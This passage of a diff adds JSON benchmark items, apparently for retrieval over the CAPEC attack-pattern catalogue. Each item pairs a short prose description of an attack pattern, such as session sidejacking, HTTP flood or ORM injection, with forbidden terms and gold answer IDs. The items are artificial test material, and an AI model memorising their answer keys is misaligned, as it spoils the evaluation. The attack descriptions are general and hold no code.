+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-573",
+  "anchor_storage": "capec:attack-pattern:573",
+  "base_id": "FR-2b3138e9eb",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Process Footprinting\nIdentifier: CAPEC-573\nDescription: An adversary exploits functionality meant to identify information about the currently running processes on the target system to an authorized user. By knowing what processes are running on the target system, the adversary can learn about the target environment as a means towards further malicious behavior.",
+  "forbidden": [
+   "CAPEC-573",
+   "Process Footprinting",
+   "capec:attack-pattern:573"
+  ],
+  "gold_ids": [
+   "CAPEC-703"
+  ],
+  "label": "AttackPattern",
+  "name": "Process Footprinting",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "IN_VIEW",
+   "target": "View"
+  }
+ },
+ {
+  "anchor": "CAPEC-192",
+  "anchor_storage": "capec:attack-pattern:192",
+  "base_id": "FR-8bc689f34b",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Protocol Analysis\nIdentifier: CAPEC-192\nDescription: An adversary engages in activities to decipher and/or decode protocol information for a network or application communication protocol used for transmitting information between interconnected nodes or systems on a packet-switched data network. While this type of analysis involves the analysis of a networking protocol inherently, it does not require the presence of an actual or physical network.",
+  "forbidden": [
+   "CAPEC-192",
+   "Protocol Analysis",
+   "capec:attack-pattern:192"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:192:consequence:1",
+   "capec:attack-pattern:192:consequence:2"
+  ],
+  "label": "AttackPattern",
+  "name": "Protocol Analysis",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_CONSEQUENCE",
+   "target": "Consequence"
+  }
+ },
+ {
+  "anchor": "CAPEC-113",
+  "anchor_storage": "capec:attack-pattern:113",
+  "base_id": "FR-5089e429ba",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Interface Manipulation\nIdentifier: CAPEC-113\nDescription: An adversary manipulates the use or processing of an interface (e.g. Application Programming Interface (API) or System-on-Chip (SoC)) resulting in an adverse impact upon the security of the system implementing the interface. This can allow the adversary to bypass access control and/or execute functionality not intended by the interface implementation, possibly compromising the system which integrates the interface. Interface manipulation can take on a number of forms including forcing the unexpected use of an interface or the use of an interface in an unintended way.",
+  "forbidden": [
+   "CAPEC-113",
+   "Interface Manipulation",
+   "capec:attack-pattern:113"
+  ],
+  "gold_ids": [
+   "CAPEC-210",
+   "CAPEC-513",
+   "CAPEC-515"
+  ],
+  "label": "AttackPattern",
+  "name": "Interface Manipulation",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "MEMBER_OF",
+   "target": "Category"
+  }
+ },
+ {
+  "anchor": "CAPEC-458",
+  "anchor_storage": "capec:attack-pattern:458",
+  "base_id": "FR-864f0c92f8",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Flash Memory Attacks\nIdentifier: CAPEC-458\nDescription: An adversary inserts malicious logic into a product or technology via flashing the on-board memory with a code-base that contains malicious logic. Various attacks exist against the integrity of flash memory, the most direct being rootkits coded into the BIOS or chipset of a device.",
+  "forbidden": [
+   "CAPEC-458",
+   "Flash Memory Attacks",
+   "capec:attack-pattern:458"
+  ],
+  "gold_ids": [
+   "CWE-1282"
+  ],
+  "label": "AttackPattern",
+  "name": "Flash Memory Attacks",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "EXPLOITS_WEAKNESS",
+   "target": "Weakness"
+  }
+ },
+ {
+  "anchor": "CAPEC-561",
+  "anchor_storage": "capec:attack-pattern:561",
+  "base_id": "FR-c9c5b30a1b",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Windows Admin Shares with Stolen Credentials\nIdentifier: CAPEC-561\nDescription: An adversary guesses or obtains (i.e. steals or purchases) legitimate Windows administrator credentials (e.g. userID/password) to access Windows Admin Shares on a local machine or within a Windows domain.",
+  "forbidden": [
+   "CAPEC-561",
+   "Windows Admin Shares with Stolen Credentials",
+   "admin",
+   "shares",
+   "with",
+   "capec:attack-pattern:561"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:561:indicator:1",
+   "capec:attack-pattern:561:indicator:2",
+   "capec:attack-pattern:561:indicator:3"
+  ],
+  "label": "AttackPattern",
+  "name": "Windows Admin Shares with Stolen Credentials",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_INDICATOR",
+   "target": "Indicator"
+  }
+ },
+ {
+  "anchor": "CAPEC-25",
+  "anchor_storage": "capec:attack-pattern:25",
+  "base_id": "FR-ec6b934399",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Forced Deadlock\nIdentifier: CAPEC-25\nDescription: The adversary triggers and exploits a deadlock condition in the target software to cause a denial of service. A deadlock can occur when two or more competing actions are waiting for each other to finish, and thus neither ever does. Deadlock conditions can be difficult to detect.",
+  "forbidden": [
+   "CAPEC-25",
+   "Forced Deadlock",
+   "forced",
+   "deadlock",
+   "capec:attack-pattern:25"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:25:step:1",
+   "capec:attack-pattern:25:step:2",
+   "capec:attack-pattern:25:step:3"
+  ],
+  "label": "AttackPattern",
+  "name": "Forced Deadlock",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_EXECUTION_STEP",
+   "target": "ExecutionStep"
+  }
+ },
+ {
+  "anchor": "CAPEC-123",
+  "anchor_storage": "capec:attack-pattern:123",
+  "base_id": "FR-9d07c1d4ff",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Buffer Manipulation\nIdentifier: CAPEC-123\nDescription: An adversary manipulates an application's interaction with a buffer in an attempt to read or modify data they shouldn't have access to. Buffer attacks are distinguished in that it is the buffer space itself that is the target of the attack rather than any code responsible for interpreting the content of the buffer. In virtually all buffer attacks the content that is placed in the buffer is immaterial. Instead, most buffer attacks involve retrieving or providing more input than can be stored in the allocated buffer, resulting in the reading or overwriting of other unintended program memory.",
+  "forbidden": [
+   "CAPEC-123",
+   "Buffer Manipulation",
+   "capec:attack-pattern:123"
+  ],
+  "gold_ids": [
+   "CAPEC-100",
+   "CAPEC-540"
+  ],
+  "label": "AttackPattern",
+  "name": "Buffer Manipulation",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "in",
+   "label": "AttackPattern",
+   "rel": "ChildOf",
+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-20",
+  "anchor_storage": "capec:attack-pattern:20",
+  "base_id": "FR-ca3ad68602",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Encryption Brute Forcing\nIdentifier: CAPEC-20\nDescription: An attacker, armed with the cipher text and the encryption algorithm used, performs an exhaustive (brute force) search on the key space to determine the key that decrypts the cipher text to obtain the plaintext.",
+  "forbidden": [
+   "CAPEC-20",
+   "Encryption Brute Forcing",
+   "capec:attack-pattern:20"
+  ],
+  "gold_ids": [
+   "CAPEC-668"
+  ],
+  "label": "AttackPattern",
+  "name": "Encryption Brute Forcing",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "CanPrecede",
+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-511",
+  "anchor_storage": "capec:attack-pattern:511",
+  "base_id": "FR-afadaeaeaf",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Infiltration of Software Development Environment\nIdentifier: CAPEC-511\nDescription: An attacker uses common delivery mechanisms such as email attachments or removable media to infiltrate the IDE (Integrated Development Environment) of a victim manufacturer with the intent of implanting malware allowing for attack control of the victim IDE environment. The attack then uses this access to exfiltrate sensitive data or information, manipulate said data or information, and conceal these actions. This will allow and aid the attack to meet the goal of future compromise of a recipient of the victim's manufactured product further down in the supply chain.",
+  "forbidden": [
+   "CAPEC-511",
+   "Infiltration of Software Development Environment",
+   "infiltration",
+   "capec:attack-pattern:511"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:511:skill:1",
+   "capec:attack-pattern:511:skill:2",
+   "capec:attack-pattern:511:skill:3"
+  ],
+  "label": "AttackPattern",
+  "name": "Infiltration of Software Development Environment",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "REQUIRES_SKILL",
+   "target": "Skill"
+  }
+ },
+ {
+  "anchor": "CAPEC-168",
+  "anchor_storage": "capec:attack-pattern:168",
+  "base_id": "FR-2211503c2f",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Windows ::DATA Alternate Data Stream\nIdentifier: CAPEC-168\nDescription: An attacker exploits the functionality of Microsoft NTFS Alternate Data Streams (ADS) to undermine system security. ADS allows multiple \"files\" to be stored in one directory entry referenced as filename:streamname. One or more alternate data streams may be stored in any file or directory. Normal Microsoft utilities do not show the presence of an ADS stream attached to a file. The additional space for the ADS is not recorded in the displayed file size. The additional space for ADS is accounted for in the used space on the volume. An ADS can be any type of file. ADS are copied by standard Microsoft utilities between NTFS volumes. ADS can be used by an attacker or intruder to hide tools, scripts, and data from detection by normal system utilities. Many anti-virus programs do not check for or scan ADS. Windows Vista does have a switch (-R) on the command line DIR command that will display alternate streams.",
+  "forbidden": [
+   "CAPEC-168",
+   "Windows ::DATA Alternate Data Stream",
+   "stream",
+   "capec:attack-pattern:168"
+  ],
+  "gold_ids": [
+   "capec:taxonomy:OWASP_Attacks:Windows_alternate_data_stream"
+  ],
+  "label": "AttackPattern",
+  "name": "Windows ::DATA Alternate Data Stream",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "MAPS_TO",
+   "target": "TaxonomyEntry"
+  }
+ },
+ {
+  "anchor": "CAPEC-488",
+  "anchor_storage": "capec:attack-pattern:488",
+  "base_id": "FR-95dfbeba89",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: HTTP Flood\nIdentifier: CAPEC-488\nDescription: An adversary may execute a flooding attack using the HTTP protocol with the intent to deny legitimate users access to a service by consuming resources at the application layer such as web services and their infrastructure. These attacks use legitimate session-based HTTP GET requests designed to consume large amounts of a server's resources. Since these are legitimate sessions this attack is very difficult to detect.",
+  "forbidden": [
+   "CAPEC-488",
+   "HTTP Flood",
+   "capec:attack-pattern:488"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:488:mitigation:1",
+   "capec:attack-pattern:488:mitigation:2",
+   "capec:attack-pattern:488:mitigation:3",
+   "capec:attack-pattern:488:mitigation:4"
+  ],
+  "label": "AttackPattern",
+  "name": "HTTP Flood",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_MITIGATION",
+   "target": "Mitigation"
+  }
+ },
+ {
+  "anchor": "CAPEC-109",
+  "anchor_storage": "capec:attack-pattern:109",
+  "base_id": "FR-c2a053731c",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Object Relational Mapping Injection\nIdentifier: CAPEC-109\nDescription: An attacker leverages a weakness present in the database access layer code generated with an Object Relational Mapping (ORM) tool or a weakness in the way that a developer used a persistence framework to inject their own SQL commands to be executed against the underlying database. The attack here is similar to plain SQL injection, except that the application does not use JDBC to directly talk to the database, but instead it uses a data access layer generated by an ORM tool or framework (e.g. Hibernate). While most of the time code generated by an ORM tool contains safe access methods that are immune to SQL injection, sometimes either due to some weakness in the generated code or due to the fact that the developer failed to use the generated access methods properly, SQL injection is still possible.",
+  "forbidden": [
+   "CAPEC-109",
+   "Object Relational Mapping Injection",
+   "relational",
+   "mapping",
+   "capec:attack-pattern:109"
+  ],
+  "gold_ids": [
+   "capec:external-reference:REF-4"
+  ],
+  "label": "AttackPattern",
+  "name": "Object Relational Mapping Injection",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_REFERENCE",
+   "target": "ExternalReference"
+  }
+ },
+ {
+  "anchor": "CAPEC-628",
+  "anchor_storage": "capec:attack-pattern:628",
+  "base_id": "FR-5c83b8d53a",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Carry-Off GPS Attack\nIdentifier: CAPEC-628\nDescription: A common form of a GPS spoofing attack, commonly termed a carry-off attack begins with an adversary broadcasting signals synchronized with the genuine signals observed by the target receiver. The power of the counterfeit signals is then gradually increased and drawn away from the genuine signals. Over time, the adversary can carry the target away from their intended destination and toward a location chosen by the adversary.",
+  "forbidden": [
+   "CAPEC-628",
+   "Carry-Off GPS Attack",
+   "carry",
+   "gps",
+   "capec:attack-pattern:628"
+  ],
+  "gold_ids": [
+   "CAPEC-627"
+  ],
+  "label": "AttackPattern",
+  "name": "Carry-Off GPS Attack",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "ChildOf",
+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-452",
+  "anchor_storage": "capec:attack-pattern:452",
+  "base_id": "FR-f007bc4196",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Infected Hardware\nIdentifier: CAPEC-452\nDescription: An adversary inserts malicious logic into hardware, typically in the form of a computer virus or rootkit. This logic is often hidden from the user of the hardware and works behind the scenes to achieve negative impacts. This pattern of attack focuses on hardware already fielded and used in operation as opposed to hardware that is still under development and part of the supply chain.",
+  "forbidden": [
+   "CAPEC-452",
+   "Infected Hardware",
+   "infected",
+   "capec:attack-pattern:452"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:452:prerequisite:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Infected Hardware",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_PREREQUISITE",
+   "target": "Prerequisite"
+  }
+ },
+ {
+  "anchor": "CAPEC-421",
+  "anchor_storage": "capec:attack-pattern:421",
+  "base_id": "FR-b0d872a9ba",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Influence Perception of Authority\nIdentifier: CAPEC-421\nDescription: An adversary uses a social engineering technique to convey a sense of authority that motivates the target to reveal specific information or take specific action. There are various techniques for producing a sense of authority during ordinary modes of communication. One common method is impersonation. By impersonating someone with a position of power within an organization, an adversary may motivate the target individual to reveal some piece of sensitive information or perform an action that benefits the adversary.",
+  "forbidden": [
+   "CAPEC-421",
+   "Influence Perception of Authority",
+   "authority",
+   "capec:attack-pattern:421"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:421:example:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Influence Perception of Authority",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_EXAMPLE",
+   "target": "Example"
+  }
+ },
+ {
+  "anchor": "CAPEC-647",
+  "anchor_storage": "capec:attack-pattern:647",
+  "base_id": "FR-8924e34b9a",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Collect Data from Registries\nIdentifier: CAPEC-647\nDescription: An adversary exploits a weakness in authorization to gather system-specific data and sensitive information within a registry (e.g., Windows Registry, Mac plist). These contain information about the system configuration, software, operating system, and security. The adversary can leverage information gathered in order to carry out further attacks.",
+  "forbidden": [
+   "CAPEC-647",
+   "Collect Data from Registries",
+   "from",
+   "registries",
+   "capec:attack-pattern:647"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:647:resource:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Collect Data from Registries",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "REQUIRES_RESOURCE",
+   "target": "Resource"
+  }
+ },
+ {
+  "anchor": "CAPEC-667",
+  "anchor_storage": "capec:attack-pattern:667",
+  "base_id": "FR-e568adf5bd",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Bluetooth Impersonation AttackS (BIAS)\nIdentifier: CAPEC-667\nDescription: An adversary disguises the MAC address of their Bluetooth enabled device to one for which there exists an active and trusted connection and authenticates successfully. The adversary can then perform malicious actions on the target Bluetooth device depending on the target\u2019s capabilities.",
+  "forbidden": [
+   "CAPEC-667",
+   "Bluetooth Impersonation AttackS (BIAS)",
+   "bluetooth",
+   "bias",
+   "capec:attack-pattern:667"
+  ],
+  "gold_ids": [
+   "CAPEC-194"
+  ],
+  "label": "AttackPattern",
+  "name": "Bluetooth Impersonation AttackS (BIAS)",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "in",
+   "label": "AttackPattern",
+   "rel": "CanPrecede",
+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-441",
+  "anchor_storage": "capec:attack-pattern:441",
+  "base_id": "FR-99e200b3a9",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Malicious Logic Insertion\nIdentifier: CAPEC-441\nDescription: An adversary installs or adds malicious logic (also known as malware) into a seemingly benign component of a fielded system. This logic is often hidden from the user of the system and works behind the scenes to achieve negative impacts. With the proliferation of mass digital storage and inexpensive multimedia devices, Bluetooth and 802.11 support, new attack vectors for spreading malware are emerging for things we once thought of as innocuous greeting cards, picture frames, or digital projectors. This pattern of attack focuses on systems already fielded and used in operation as opposed to systems and their components that are still under development and part of the supply chain.",
+  "forbidden": [
+   "CAPEC-441",
+   "Malicious Logic Insertion",
+   "insertion",
+   "capec:attack-pattern:441"
+  ],
+  "gold_ids": [
+   "CAPEC-703"
+  ],
+  "label": "AttackPattern",
+  "name": "Malicious Logic Insertion",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "IN_VIEW",
+   "target": "View"
+  }
+ },
+ {
+  "anchor": "CAPEC-102",
+  "anchor_storage": "capec:attack-pattern:102",
+  "base_id": "FR-778262393e",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Session Sidejacking\nIdentifier: CAPEC-102\nDescription: Session sidejacking takes advantage of an unencrypted communication channel between a victim and target system. The attacker sniffs traffic on a network looking for session tokens in unencrypted traffic. Once a session token is captured, the attacker performs malicious actions by using the stolen token with the targeted application to impersonate the victim. This attack is a specific method of session hijacking, which is exploiting a valid session token to gain unauthorized access to a target system or information. Other methods to perform a session hijacking are session fixation, cross-site scripting, or compromising a user or server machine and stealing the session token.",
+  "forbidden": [
+   "CAPEC-102",
+   "Session Sidejacking",
+   "sidejacking",
+   "capec:attack-pattern:102"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:102:consequence:1",
+   "capec:attack-pattern:102:consequence:2",
+   "capec:attack-pattern:102:consequence:3",
+   "capec:attack-pattern:102:consequence:4"
+  ],
+  "label": "AttackPattern",
+  "name": "Session Sidejacking",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_CONSEQUENCE",
+   "target": "Consequence"
+  }
+ },
+ {
+  "anchor": "CAPEC-22",
+  "anchor_storage": "capec:attack-pattern:22",
+  "base_id": "FR-15f8d187a3",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Exploiting Trust in Client\nIdentifier: CAPEC-22\nDescription: An attack of this type exploits vulnerabilities in client/server communication channel authentication and data integrity. It leverages the implicit trust a server places in the client, or more importantly, that which the server believes is the client. An attacker executes this type of attack by communicating directly with the server where the server believes it is communicating only with a valid client. There are numerous variations of this type of attack.",
+  "forbidden": [
+   "CAPEC-22",
+   "Exploiting Trust in Client",
+   "capec:attack-pattern:22"
+  ],
+  "gold_ids": [
+   "CAPEC-225",
+   "CAPEC-512",
+   "CAPEC-513"
+  ],
+  "label": "AttackPattern",
+  "name": "Exploiting Trust in Client",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "MEMBER_OF",
+   "target": "Category"
+  }
+ },
+ {
+  "anchor": "CAPEC-173",
+  "anchor_storage": "capec:attack-pattern:173",
+  "base_id": "FR-d34f0d0ce5",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Action Spoofing\nIdentifier: CAPEC-173\nDescription: An adversary is able to disguise one action for another and therefore trick a user into initiating one type of action when they intend to initiate a different action. For example, a user might be led to believe that clicking a button will submit a query, but in fact it downloads software. Adversaries may perform this attack through social means, such as by simply convincing a victim to perform the action or relying on a user's natural inclination to do so, or through technical means, such as a clickjacking attack where a user sees one interface but is actually interacting with a second, invisible, interface.",
+  "forbidden": [
+   "CAPEC-173",
+   "Action Spoofing",
+   "capec:attack-pattern:173"
+  ],
+  "gold_ids": [
+   "CWE-451"
+  ],
+  "label": "AttackPattern",
+  "name": "Action Spoofing",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "EXPLOITS_WEAKNESS",
+   "target": "Weakness"
+  }
+ },
+ {
+  "anchor": "CAPEC-542",
+  "anchor_storage": "capec:attack-pattern:542",
+  "base_id": "FR-1a2d48037f",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Targeted Malware\nIdentifier: CAPEC-542\nDescription: An adversary develops targeted malware that takes advantage of a known vulnerability in an organizational information technology environment. The malware crafted for these attacks is based specifically on information gathered about the technology environment. Successfully executing the malware enables an adversary to achieve a wide variety of negative technical impacts.",
+  "forbidden": [
+   "CAPEC-542",
+   "Targeted Malware",
+   "capec:attack-pattern:542"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:542:indicator:1",
+   "capec:attack-pattern:542:indicator:2",
+   "capec:attack-pattern:542:indicator:3"
+  ],
+  "label": "AttackPattern",
+  "name": "Targeted Malware",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_INDICATOR",
+   "target": "Indicator"
+  }
+ },
+ {
+  "anchor": "CAPEC-111",
+  "anchor_storage": "capec:attack-pattern:111",
+  "base_id": "FR-05fb45a34c",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: JSON Hijacking (aka JavaScript Hijacking)\nIdentifier: CAPEC-111\nDescription: An attacker targets a system that uses JavaScript Object Notation (JSON) as a transport mechanism between the client and the server (common in Web 2.0 systems using AJAX) to steal possibly confidential information transmitted from the server back to the client inside the JSON object by taking advantage of the loophole in the browser's Same Origin Policy that does not prohibit JavaScript from one website to be included and executed in the context of another website.",
+  "forbidden": [
+   "CAPEC-111",
+   "JSON Hijacking (aka JavaScript Hijacking)",
+   "json",
+   "aka",
+   "javascript",
+   "capec:attack-pattern:111"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:111:step:1",
+   "capec:attack-pattern:111:step:2",
+   "capec:attack-pattern:111:step:3"
+  ],
+  "label": "AttackPattern",
+  "name": "JSON Hijacking (aka JavaScript Hijacking)",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_EXECUTION_STEP",
+   "target": "ExecutionStep"
+  }
+ },
+ {
+  "anchor": "CAPEC-620",
+  "anchor_storage": "capec:attack-pattern:620",
+  "base_id": "FR-98dd5f50f5",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Drop Encryption Level\nIdentifier: CAPEC-620\nDescription: An attacker forces the encryption level to be lowered, thus enabling a successful attack against the encrypted data.",
+  "forbidden": [
+   "CAPEC-620",
+   "Drop Encryption Level",
+   "drop",
+   "capec:attack-pattern:620"
+  ],
+  "gold_ids": [
+   "CAPEC-606"
+  ],
+  "label": "AttackPattern",
+  "name": "Drop Encryption Level",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "in",
+   "label": "AttackPattern",
+   "rel": "ChildOf",
+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-383",
+  "anchor_storage": "capec:attack-pattern:383",
+  "base_id": "FR-9c8ac0fae3",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Harvesting Information via API Event Monitoring\nIdentifier: CAPEC-383\nDescription: An adversary hosts an event within an application framework and then monitors the data exchanged during the course of the event for the purpose of harvesting any important data leaked during the transactions. One example could be harvesting lists of usernames or userIDs for the purpose of sending spam messages to those users. One example of this type of attack involves the adversary creating an event within the sub-application. Assume the adversary hosts a \"virtual sale\" of rare items. As other users enter the event, the attacker records via AiTM (CAPEC-94) proxy the user_ids and usernames of everyone who attends. The adversary would then be able to spam those users within the application using an automated script.",
+  "forbidden": [
+   "CAPEC-383",
+   "Harvesting Information via API Event Monitoring",
+   "harvesting",
+   "event",
+   "monitoring",
+   "capec:attack-pattern:383"
+  ],
+  "gold_ids": [
+   "CAPEC-94"
+  ],
+  "label": "AttackPattern",
+  "name": "Harvesting Information via API Event Monitoring",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "CanPrecede",
+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-224",
+  "anchor_storage": "capec:attack-pattern:224",
+  "base_id": "FR-5b0d0c21e8",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Fingerprinting\nIdentifier: CAPEC-224\nDescription: An adversary compares output from a target system to known indicators that uniquely identify specific details about the target. Most commonly, fingerprinting is done to determine operating system and application versions. Fingerprinting can be done passively as well as actively. Fingerprinting by itself is not usually detrimental to the target. However, the information gathered through fingerprinting often enables an adversary to discover existing weaknesses in the target.",
+  "forbidden": [
+   "CAPEC-224",
+   "Fingerprinting",
+   "capec:attack-pattern:224"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:224:skill:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Fingerprinting",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "REQUIRES_SKILL",
+   "target": "Skill"
+  }
+ },
+ {
+  "anchor": "CAPEC-541",
+  "anchor_storage": "capec:attack-pattern:541",
+  "base_id": "FR-00c2a7a122",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Application Fingerprinting\nIdentifier: CAPEC-541\nDescription: An adversary engages in fingerprinting activities to determine the type or version of an application installed on a remote target.",
+  "forbidden": [
+   "CAPEC-541",
+   "Application Fingerprinting",
+   "capec:attack-pattern:541"
+  ],
+  "gold_ids": [
+   "capec:taxonomy:ATTACK:1592.002"
+  ],
+  "label": "AttackPattern",
+  "name": "Application Fingerprinting",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "MAPS_TO",
+   "target": "TaxonomyEntry"
+  }
+ },
+ {
+  "anchor": "CAPEC-110",
+  "anchor_storage": "capec:attack-pattern:110",
+  "base_id": "FR-08aa79c744",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: SQL Injection through SOAP Parameter Tampering\nIdentifier: CAPEC-110\nDescription: An attacker modifies the parameters of the SOAP message that is sent from the service consumer to the service provider to initiate a SQL injection attack. On the service provider side, the SOAP message is parsed and parameters are not properly validated before being used to access a database in a way that does not use parameter binding, thus enabling the attacker to control the structure of the executed SQL query. This pattern describes a SQL injection attack with the delivery mechanism being a SOAP message.",
+  "forbidden": [
+   "CAPEC-110",
+   "SQL Injection through SOAP Parameter Tampering",
+   "capec:attack-pattern:110"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:110:mitigation:1",
+   "capec:attack-pattern:110:mitigation:2",
+   "capec:attack-pattern:110:mitigation:3"
+  ],
+  "label": "AttackPattern",
+  "name": "SQL Injection through SOAP Parameter Tampering",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_MITIGATION",
+   "target": "Mitigation"
+  }
+ },
+ {
+  "anchor": "CAPEC-496",
+  "anchor_storage": "capec:attack-pattern:496",
+  "base_id": "FR-9a9374391c",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: ICMP Fragmentation\nIdentifier: CAPEC-496\nDescription: An attacker may execute a ICMP Fragmentation attack against a target with the intention of consuming resources or causing a crash. The attacker crafts a large number of identical fragmented IP packets containing a portion of a fragmented ICMP message. The attacker these sends these messages to a target host which causes the host to become non-responsive. Another vector may be sending a fragmented ICMP message to a target host with incorrect sizes in the header which causes the host to hang.",
+  "forbidden": [
+   "CAPEC-496",
+   "ICMP Fragmentation",
+   "fragmentation",
+   "capec:attack-pattern:496"
+  ],
+  "gold_ids": [
+   "capec:external-reference:REF-425"
+  ],
+  "label": "AttackPattern",
+  "name": "ICMP Fragmentation",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_REFERENCE",
+   "target": "ExternalReference"
+  }
+ },
+ {
+  "anchor": "CAPEC-518",
+  "anchor_storage": "capec:attack-pattern:518",
+  "base_id": "FR-0bc4495318",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Documentation Alteration to Produce Under-performing Systems\nIdentifier: CAPEC-518\nDescription: An attacker with access to a manufacturer's documentation alters the descriptions of system capabilities with the intent of causing errors in derived system requirements, impacting the overall effectiveness and capability of the system, allowing an attacker to take advantage of the introduced system capability flaw once the system is deployed.",
+  "forbidden": [
